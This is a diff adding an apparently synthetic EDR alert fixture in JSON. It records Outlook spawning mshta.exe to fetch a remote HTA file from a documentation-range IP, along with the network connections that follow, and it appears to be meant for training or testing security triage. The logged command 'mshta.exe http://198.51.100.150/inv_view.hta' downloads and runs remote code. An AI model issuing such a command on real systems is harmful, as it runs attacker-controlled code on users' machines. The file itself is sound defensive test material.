@@ -1,0 +1,57 @@
+{
+ "alert_id": "HOLD-01",
+ "title": "Outlook launched mshta with a remote URL",
+ "source": "EDR",
+ "host": "WS-PRC-07",
+ "description": "mshta.exe started as a child of OUTLOOK.EXE.",
+ "process_events": [
+  {
+   "timestamp": "2026-11-10T14:00:00Z",
+   "pid": 2000,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\swong"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:30Z",
+   "pid": 3200,
+   "ppid": 2000,
+   "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE",
+   "command_line": "OUTLOOK.EXE",
+   "user": "CORP\\swong"
+  },
+  {
+   "timestamp": "2026-11-10T14:01:35Z",
+   "pid": 3260,
+   "ppid": 3200,
+   "image": "C:\\Windows\\System32\\mshta.exe",
+   "command_line": "mshta.exe http://198.51.100.150/inv_view.hta",
+   "user": "CORP\\swong"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-11-10T14:01:36Z",
+   "pid": 3260,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.150",
+   "dst_port": 80,
+   "protocol": "tcp",
+   "bytes_out": 300,
+   "bytes_in": 18000,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:01:39Z",
+   "pid": 3260,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.150",
+   "dst_port": 80,
+   "protocol": "tcp",
+   "bytes_out": 280,
+   "bytes_in": 4000,
+   "domain": null
+  }
+ ]
+}
